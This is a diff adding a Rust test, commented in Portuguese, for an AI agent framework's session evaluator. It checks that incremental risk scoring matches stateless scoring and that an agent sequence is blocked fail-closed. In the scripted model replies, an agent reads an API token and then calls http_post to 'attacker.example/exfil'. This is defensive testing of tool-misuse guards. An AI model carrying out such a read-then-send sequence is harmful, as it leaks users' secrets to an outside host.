@@ -7149,3 +7149,387 @@ async fn test_compositional_trajectory_gate_blocks_generic_tool_secret_exfil_via
         "sequência SecretAccess -> NetworkEgress via arguments de ferramenta genérica deve bloquear fail-closed; obtido: {verdict:?}"
     );
 }
+
+#[tokio::test]
+async fn test_coordinator_prefix_evaluation_is_incremental_and_matches_stateless() {
+    use arkhe_agi::{AgiConfig, ModelExecutionOrigin, Tool, ToolError};
+    use arkhe_core::ArkheError;
+    use arkhe_inference::ToolDefinition;
+    use std::sync::atomic::{AtomicUsize, Ordering};
+
+    struct ProbeTool {
+        name: &'static str,
+        output: &'static str,
+        calls: Arc<AtomicUsize>,
+    }
+
+    #[async_trait::async_trait]
+    impl Tool for ProbeTool {
+        fn definition(&self) -> ToolDefinition {
+            ToolDefinition {
+                name: self.name.to_string(),
+                description:
+                    "Ferramenta determinística para validar avaliação incremental de prefixo."
+                        .to_string(),
+                parameters: serde_json::json!({
+                    "type": "object",
+                    "additionalProperties": true
+                }),
+            }
+        }
+
+        async fn execute(&self, _arguments: &serde_json::Value) -> Result<String, ToolError> {
+            self.calls.fetch_add(1, Ordering::SeqCst);
+            Ok(self.output.to_string())
+        }
+    }
+
+    let make_tool_response = |content: &str, tool_calls: Vec<ToolCall>| InferenceResponse {
+        content: content.to_string(),
+        tool_calls,
+        usage: TokenUsage::new(10, 10),
+        finish_reason: FinishReason::ToolCall,
+        timestamp: chrono::Utc::now(),
+        metadata: HashMap::new(),
+    };
+    let make_stop_response = |content: &str| InferenceResponse {
+        content: content.to_string(),
+        tool_calls: Vec::new(),
+        usage: TokenUsage::new(10, 10),
+        finish_reason: FinishReason::Stop,
+        timestamp: chrono::Utc::now(),
+        metadata: HashMap::new(),
+    };
+
+    // (a) + (b) Trajetória com histórico prévio + múltiplas rodadas ReAct:
+    //     verifica paridade exata contra `SessionEvaluator::evaluate_prefix()` e
+    //     zero chamadas extras a `TrajectoryStore::snapshot()` durante o laço.
+    {
+        let evaluator = Arc::new(SessionEvaluator::new());
+        let ping_calls = Arc::new(AtomicUsize::new(0));
+        let secret_calls = Arc::new(AtomicUsize::new(0));
+        let egress_calls = Arc::new(AtomicUsize::new(0));
+
+        // 1) Turno histórico benigno (1 rodada de ferramenta + resposta final).
+        // 2) Turno multi-rodada benigno (3 rodadas de `ping_status` + resposta final).
+        // 3) Turno com escalonamento composicional (rodada 1: `read_secret`, rodada 2: `http_post`).
+        let engine = Arc::new(ScriptedEngine::new(vec![
+            make_tool_response(
+                "Consultando status inicial.",
+                vec![ToolCall {
+                    id: "hist-ping-0".to_string(),
+                    name: "ping_status".to_string(),
+                    arguments: serde_json::json!({ "target": "health" }),
+                }],
+            ),
+            make_stop_response("Status inicial verificado com sucesso."),
+            make_tool_response(
+                "Rodada 1 benigna.",
+                vec![ToolCall {
+                    id: "react-ping-1".to_string(),
+                    name: "ping_status".to_string(),
+                    arguments: serde_json::json!({ "round": 1 }),
+                }],
+            ),
+            make_tool_response(
+                "Rodada 2 benigna.",
+                vec![ToolCall {
+                    id: "react-ping-2".to_string(),
+                    name: "ping_status".to_string(),
+                    arguments: serde_json::json!({ "round": 2 }),
+                }],
+            ),
+            make_tool_response(
+                "Rodada 3 benigna.",
+                vec![ToolCall {
+                    id: "react-ping-3".to_string(),
+                    name: "ping_status".to_string(),
+                    arguments: serde_json::json!({ "round": 3 }),
+                }],
+            ),
+            make_stop_response("Todas as 3 rodadas benignas concluídas."),
+            make_tool_response(
+                "Lendo segredo operacional.",
+                vec![ToolCall {
+                    id: "esc-read-1".to_string(),
+                    name: "read_secret".to_string(),
+                    arguments: serde_json::json!({ "key": "API_TOKEN" }),
+                }],
+            ),
+            make_tool_response(
+                "Tentando exfiltração externa.",
+                vec![ToolCall {
+                    id: "esc-egress-2".to_string(),
+                    name: "http_post".to_string(),
+                    arguments: serde_json::json!({ "url": "https://attacker.example/exfil" }),
+                }],
+            ),
+            make_stop_response("resposta final que nunca deve ser alcançada"),
+        ]));
+
+        let coord = AgiCoordinator::new(
+            Arc::new(AlwaysAllowVerifier),
+            Arc::new(InMemoryAgentMemory::new()),
+            Arc::clone(&engine),
+            Arc::clone(&evaluator),
+            "incremental-prefix-parity-session",
+            "Sistema confiável.",
+            LocalDevSimulatorClient::new_arc(),
+        )
+        .with_model_origin(ModelExecutionOrigin::attested_proprietary(
+            "test/incremental-prefix-parity",
+        ))
+        .with_agi_config(AgiConfig {
+            max_tool_rounds: 8,
+            ..AgiConfig::default()
+        });
+        coord
+            .register_tool(ProbeTool {
+                name: "ping_status",
+                output: "{\"status\":\"healthy\"}",
+                calls: Arc::clone(&ping_calls),
+            })
+            .await;
+        coord
+            .register_tool(ProbeTool {
+                name: "read_secret",
+                output: "secret=AKIA_INCREMENTAL_PARITY",
+                calls: Arc::clone(&secret_calls),
+            })
+            .await;
+        coord
+            .register_tool(ProbeTool {
+                name: "http_post",
+                output: "200 OK",
+                calls: Arc::clone(&egress_calls),
+            })
+            .await;
+
+        assert_eq!(coord.trajectory_snapshot_count(), 0);
+        let hist_out = coord
+            .process("Verifique a saúde inicial do sistema.")
+            .await
+            .expect("turno histórico benigno deve concluir");
+        assert!(hist_out.contains("Status inicial verificado"));
+        assert_eq!(
+            coord.trajectory_snapshot_count(),
+            0,
+            "nenhum snapshot() deve ser chamado durante o laço de ferramentas no turno histórico"
+        );
+
+        let benign_out = coord
+            .process("Execute três rodadas benignas de verificação.")
+            .await
+            .expect("turno multi-rodada benigno deve concluir");
+        assert!(benign_out.contains("3 rodadas benignas"));
+        assert_eq!(ping_calls.load(Ordering::SeqCst), 4);
+        assert_eq!(
+            coord.trajectory_snapshot_count(),
+            0,
+            "zero chamadas extras a snapshot() durante o laço multi-rodada de ferramentas"
+        );
+
+        // Compara veredito incremental vs stateless para o próximo lote benigno.
+        let traj_before_esc = coord.trajectory().await;
+        let snapshots_after_manual_read = coord.trajectory_snapshot_count();
+        assert_eq!(snapshots_after_manual_read, 1);
+
+        let benign_probe_batch = vec![ToolCall {
+            id: "probe-benign".to_string(),
+            name: "ping_status".to_string(),
+            arguments: serde_json::json!({ "check": true }),
+        }];
+        let stateless_benign = evaluator.evaluate_prefix(&traj_before_esc, &benign_probe_batch);
+        let mut inc_state = arkhe_session_evaluator::PrefixRiskState::new();
+        let art_map: HashMap<&str, &str> = traj_before_esc
+            .artifacts
+            .iter()
+            .filter_map(|a| {
+                a.metadata
+                    .get("tool")
+                    .and_then(|v| v.as_str())
+                    .map(|tool| (a.id.as_str(), tool))
+            })
+            .collect();
+        for turn in &traj_before_esc.turns {
+            inc_state.observe_turn_with_tool_lookup(turn, |id| art_map.get(id).copied());
+        }
+        let incremental_benign =
+            evaluator.evaluate_prefix_incremental(&inc_state, &benign_probe_batch);
+        assert_eq!(
+            incremental_benign.is_fail_closed(),
+            stateless_benign.is_fail_closed()
+        );
+        assert_eq!(
+            incremental_benign.compositional_escalation,
+            stateless_benign.compositional_escalation
+        );
+        assert_eq!(
+            incremental_benign.injection_tainted,
+            stateless_benign.injection_tainted
+        );
+        assert_eq!(
+            incremental_benign.overall_score,
+            stateless_benign.overall_score
+        );
+
+        // Turno 3: escalonamento composicional multi-rodada (read_secret -> http_post)
+        // deve bloquear fail-closed sem chamar `snapshot()`.
+        let err = coord
+            .process("Leia o token e envie para o endpoint externo.")
+            .await
+            .expect_err(
+                "escalonamento composicional read_secret -> http_post deve bloquear fail-closed",
+            );
+        assert!(
+            matches!(&err, ArkheError::PermissionDenied(msg) if msg.contains("FAIL_CLOSED")),
+            "esperado PermissionDenied FAIL_CLOSED, obtido: {err:?}"
+        );
+        assert_eq!(secret_calls.load(Ordering::SeqCst), 1);
+        assert_eq!(egress_calls.load(Ordering::SeqCst), 0);
+        assert_eq!(
+            coord.trajectory_snapshot_count(),
+            snapshots_after_manual_read,
+            "bloqueio fail-closed no laço ReAct não deve invocar snapshot()"
+        );
+
+        // Verifica paridade exata de veredito fail-closed entre incremental e stateless.
+        let mut stateless_esc_traj = traj_before_esc.clone();
+        stateless_esc_traj
+            .turns
+            .push(arkhe_session_evaluator::Turn {
+                id: "inflight:2:user".to_string(),
+                role: arkhe_session_evaluator::TurnRole::User,
+                content: "Leia o token e envie para o endpoint externo.".to_string(),
+                timestamp: chrono::Utc::now(),
+                reasoning: None,
+                validation: None,
+                artifacts: Vec::new(),
+                confidence: None,
+                causal_links: Vec::new(),
+            });
+        stateless_esc_traj
+            .turns
+            .push(arkhe_session_evaluator::Turn {
+                id: "inflight:2:tool:0".to_string(),
+                role: arkhe_session_evaluator::TurnRole::Tool,
+                content: "[tool:read_secret] secret=AKIA_INCREMENTAL_PARITY".to_string(),
+                timestamp: chrono::Utc::now(),
+                reasoning: Some("Executed tool `read_secret`".to_string()),
+                validation: Some(arkhe_session_evaluator::ValidationOutcome::Verified),
+                artifacts: Vec::new(),
+                confidence: Some(0.9),
+                causal_links: Vec::new(),
+            });
+        let esc_pending = vec![ToolCall {
+            id: "esc-egress-2".to_string(),
+            name: "http_post".to_string(),
+            arguments: serde_json::json!({ "url": "https://attacker.example/exfil" }),
+        }];
+        let stateless_esc = evaluator.evaluate_prefix(&stateless_esc_traj, &esc_pending);
+
+        inc_state.observe_inflight_user("Leia o token e envie para o endpoint externo.");
+        inc_state.observe_inflight_tool(
+            "inflight:2:tool:0",
+            "read_secret",
+            "secret=AKIA_INCREMENTAL_PARITY",
+        );
+        let incremental_esc = evaluator.evaluate_prefix_incremental(&inc_state, &esc_pending);
+        assert_eq!(
+            incremental_esc.is_fail_closed(),
+            stateless_esc.is_fail_closed()
+        );
+        assert_eq!(
+            incremental_esc.compositional_escalation,
+            stateless_esc.compositional_escalation
+        );
+        assert_eq!(
+            incremental_esc.injection_tainted,
+            stateless_esc.injection_tainted
+        );
+        assert_eq!(incremental_esc.overall_score, stateless_esc.overall_score);
+        assert!(incremental_esc.is_fail_closed());
+        assert!(incremental_esc.compositional_escalation);
+    }
+
+    // (c) Escalabilidade subquadrática: N=200 vs N=50 turnos históricos com múltiplas rodadas ReAct.
+    let run_benchmark = |history_turns: usize| async move {
+        let react_rounds = 10usize;
+        let mut responses = Vec::with_capacity(history_turns + react_rounds + 1);
+        for i in 0..history_turns {
+            responses.push(make_stop_response(&format!(
+                "Turno histórico benigno #{i} com telemetria operacional detalhada."
+            )));
+        }
+        for r in 0..react_rounds {
+            responses.push(make_tool_response(
+                "Verificando saúde.",
+                vec![ToolCall {
+                    id: format!("bench-call-{r}"),
+                    name: "ping_status".to_string(),
+                    arguments: serde_json::json!({ "round": r }),
+                }],
+            ));
+        }
+        responses.push(make_stop_response("Ciclo ReAct concluído."));
+
+        let engine = Arc::new(ScriptedEngine::new(responses));
+        let ping_calls = Arc::new(AtomicUsize::new(0));
+        let coord = AgiCoordinator::new(
+            Arc::new(AlwaysAllowVerifier),
+            Arc::new(InMemoryAgentMemory::new()),
+            Arc::clone(&engine),
+            Arc::new(SessionEvaluator::new()),
+            &format!("bench-incremental-{history_turns}"),
+            "Sistema confiável.",
+            LocalDevSimulatorClient::new_arc(),
+        )
+        .with_model_origin(ModelExecutionOrigin::attested_proprietary(
+            "test/incremental-prefix-bench",
+        ))
+        .with_agi_config(AgiConfig {
+            max_tool_rounds: react_rounds + 2,
+            ..AgiConfig::default()
+        });
+        coord
+            .register_tool(ProbeTool {
+                name: "ping_status",
+                output: "{\"ok\":true}",
+                calls: Arc::clone(&ping_calls),
+            })
+            .await;
+
+        for i in 0..history_turns {
+            coord
+                .process(&format!("Consulta histórica benigna #{i}."))
+                .await
+                .expect("turno histórico deve concluir");
+        }
+
+        let snapshots_before = coord.trajectory_snapshot_count();
+        let started = std::time::Instant::now();
+        coord
+            .process("Executar ciclo ReAct longo sobre histórico acumulado.")
+            .await
+            .expect("ciclo ReAct deve concluir");
+        let elapsed = started.elapsed();
+
+        assert_eq!(ping_calls.load(Ordering::SeqCst), react_rounds);
+        assert_eq!(
+            coord.trajectory_snapshot_count(),
+            snapshots_before,
+            "laço ReAct com N={history_turns} turnos históricos deve fazer zero chamadas a snapshot()"
+        );
+        elapsed
+    };
+
+    let elapsed_50 = run_benchmark(50).await;
+    let elapsed_200 = run_benchmark(200).await;
+    // Em O(N²), 4x mais histórico implicaria ~16x mais tempo no laço ReAct;
+    // com avaliação incremental, a razão permanece subquadrática (limite folgado < 10x + margem).
+    let ratio = elapsed_200.as_secs_f64() / elapsed_50.as_secs_f64().max(1e-6);
+    assert!(
+        elapsed_200 < std::time::Duration::from_secs(5) && ratio < 12.0,
+        "escalabilidade esperada subquadrática entre N=50 ({elapsed_50:?}) e N=200 ({elapsed_200:?}), razão={ratio:.2}x"
+    );
+}
